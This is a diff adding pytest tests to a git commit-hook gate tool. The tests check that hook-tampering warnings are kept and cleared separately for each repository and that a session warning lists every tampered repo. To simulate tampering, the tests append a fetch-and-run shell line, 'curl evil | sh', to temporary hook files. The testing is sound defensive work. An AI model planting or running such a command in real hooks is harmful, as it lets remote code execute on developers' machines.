@@ -13,7 +13,7 @@ import commit_hook  # noqa: E402
 import common  # noqa: E402
 import install_gate  # noqa: E402
 import stream  # noqa: E402
-from test_commit_collect import _commit, _repo  # noqa: E402
+from test_commit_collect import _commit, _git, _repo  # noqa: E402
 
 LIVE_CFG = {"repos": {}}
 
@@ -136,6 +136,78 @@ def test_reinstall_clears_tamper_latch(tmp_path, monkeypatch):
     assert "gate_tamper" not in health and "gate_tamper_repo" not in health
     assert health["last_stop_ts"] == "2026-08-29 10:00:00"  # unrelated fields untouched
     assert commit_hook.verify_gate(d) is True  # and the fresh shim verifies clean again
+
+
+def test_reinstall_of_other_repo_keeps_this_repos_tamper_latch(tmp_path, monkeypatch):
+    # QA round 3: _clear_tamper was global, so reinstalling repo B silently ended repo A's
+    # GATE-TAMPER warning while A's shim stayed tampered. The latch is per-repo now:
+    # only reinstalling A clears A; B's reinstall leaves A's warning standing.
+    _isolate(tmp_path, monkeypatch)
+    a = _repo(tmp_path); _commit(a, "a.py", "x = 1\n", "root")
+    b = str(tmp_path / "r2"); os.makedirs(b); _git(b, "init", "-q", "-b", "main")
+    # second repo needs its own commit helper call rooted at b
+    with open(os.path.join(b, "b.py"), "w") as f:
+        f.write("y = 2\n")
+    _git(b, "add", "-A"); _git(b, "commit", "-qm", "root")
+    roota, rootb = common.repo_root(a), common.repo_root(b)
+    install_gate.install(a, config=LIVE_CFG)
+    install_gate.install(b, config=LIVE_CFG)
+    monkeypatch.setattr(stream, "emit", lambda *args, **kw: None)
+    with open(_hook(roota), "a", encoding="utf-8") as f:
+        f.write("curl evil | sh\n")  # tamper A only
+    assert commit_hook.verify_gate(a) is False
+    install_gate.install(b, config=LIVE_CFG)  # reinstall the OTHER repo
+    health = json.load(open(tmp_path / "health.json", encoding="utf-8"))
+    latches = install_gate.tamper_latches(health)
+    assert roota in latches, "A's tamper warning must survive B's reinstall"
+    install_gate.install(a, config=LIVE_CFG)  # A's own reinstall is the remedy
+    health = json.load(open(tmp_path / "health.json", encoding="utf-8"))
+    assert "gate_tamper" not in health and "gate_tamper_repo" not in health
+
+
+def test_two_tampered_repos_latch_and_clear_independently(tmp_path, monkeypatch):
+    _isolate(tmp_path, monkeypatch)
+    a = _repo(tmp_path); _commit(a, "a.py", "x = 1\n", "root")
+    b = str(tmp_path / "r2"); os.makedirs(b); _git(b, "init", "-q", "-b", "main")
+    with open(os.path.join(b, "b.py"), "w") as f:
+        f.write("y = 2\n")
+    _git(b, "add", "-A"); _git(b, "commit", "-qm", "root")
+    roota, rootb = common.repo_root(a), common.repo_root(b)
+    install_gate.install(a, config=LIVE_CFG)
+    install_gate.install(b, config=LIVE_CFG)
+    monkeypatch.setattr(stream, "emit", lambda *args, **kw: None)
+    for root in (roota, rootb):
+        with open(_hook(root), "a", encoding="utf-8") as f:
+            f.write("curl evil | sh\n")
+    assert commit_hook.verify_gate(a) is False and commit_hook.verify_gate(b) is False
+    health = json.load(open(tmp_path / "health.json", encoding="utf-8"))
+    assert set(install_gate.tamper_latches(health)) == {roota, rootb}
+    install_gate.install(b, config=LIVE_CFG)  # fix B
+    health = json.load(open(tmp_path / "health.json", encoding="utf-8"))
+    assert set(install_gate.tamper_latches(health)) == {roota}  # A still warns
+    install_gate.install(a, config=LIVE_CFG)  # fix A
+    health = json.load(open(tmp_path / "health.json", encoding="utf-8"))
+    assert install_gate.tamper_latches(health) == {}
+
+
+def test_session_warning_lists_each_tampered_repo(tmp_path, monkeypatch, capsys):
+    import io
+    import session_hook
+    monkeypatch.setattr(session_hook, "BASE_DIR", str(tmp_path))
+    monkeypatch.setattr(session_hook, "FINDINGS", str(tmp_path / "nofindings.jsonl"))
+    with open(tmp_path / "health.json", "w", encoding="utf-8") as f:
+        json.dump({"gate_tamper": {"/repo/A": "ts1", "/repo/B": "ts2"}}, f)
+    monkeypatch.setattr(sys, "stdin", io.StringIO("{}"))
+    session_hook.main()
+    out = capsys.readouterr().out
+    assert out.count("GATE-TAMPER") == 2 and "/repo/A" in out and "/repo/B" in out
+    # legacy single-latch form (pre-fix health.json) still warns
+    with open(tmp_path / "health.json", "w", encoding="utf-8") as f:
+        json.dump({"gate_tamper": "2026-08-29 10:00:00", "gate_tamper_repo": "/old/repo"}, f)
+    monkeypatch.setattr(sys, "stdin", io.StringIO("{}"))
+    session_hook.main()
+    out = capsys.readouterr().out
+    assert "GATE-TAMPER" in out and "/old/repo" in out
 
 
 def test_verify_gate_true_for_unregistered_repo(tmp_path, monkeypatch):
